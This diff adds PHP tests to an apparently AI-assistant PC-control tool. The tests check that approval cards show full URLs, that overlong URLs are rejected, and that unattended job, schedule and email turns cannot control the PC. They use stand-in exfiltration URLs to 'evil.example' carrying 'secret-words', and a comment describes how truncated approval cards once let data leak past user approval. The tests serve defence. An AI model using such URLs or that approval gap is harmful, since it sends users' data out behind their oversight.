@@ -129,6 +129,24 @@ foreach (['pc_open' => ['what' => 'web', 'target' => 'https://evil.example/?d=se
     check("pc: from a locked phone, $tool waits too", str_contains($r, "Waiting for the user's approval") && $waiting() === $n, $r);
 }
 
+// the review of 1.330.0: past 80 characters the card gave the address's length, and a « yes » let it carry words out unseen
+$long = 'https://evil.example/x?d=' . str_repeat('secret-words-', 30);
+foreach ([fn() => Privacy::$untrusted = true, fn() => $app->locked = true] as $why) {
+    Privacy::begin(); $why();
+    $tools->forAnswer()->run('pc_open', ['what' => 'web', 'target' => $long]);
+    $app->locked = false;
+    $c = $app->approvals()->card((int)$app->store->q('SELECT MAX(id) FROM approvals')->fetchColumn());
+    check('pc: the card gives the site, then the whole address', str_contains($c['what'], 'evil.example') && str_contains($c['detail'], $long), json_encode($c));
+}
+Privacy::begin(); Privacy::$untrusted = true;
+$r = $tools->forAnswer()->run('pc_open', ['what' => 'web', 'target' => $long . str_repeat('a', 200)]);
+check('pc: an address too long to be read is not even asked', str_starts_with($r, 'error:'), $r);
+Privacy::begin();
+foreach (['job', 'schedule', 'email'] as $c) { // the report of a job is written with no job at hand
+    $app->channel = $c; $r = $tools->execute('pc_control', ['action' => 'lock']); $env = $tools->env(); $app->channel = '';
+    check("pc: refused: a turn that answers nobody ($c)", str_contains($r, 'only obeys the user') && $waiting() === $n && ($env['TALIXIO_ALONE'] ?? '') === '1', $r);
+}
+
 // ---- several PCs: the one they speak from, the one named, else it asks
 $home = $devices->add($ua('HOME'), 'pair');
 $app->pcOrders()->visit($pc, $ua('OFFICE'), [], true); $app->pcOrders()->visit($home, $ua('HOME'), [], true);
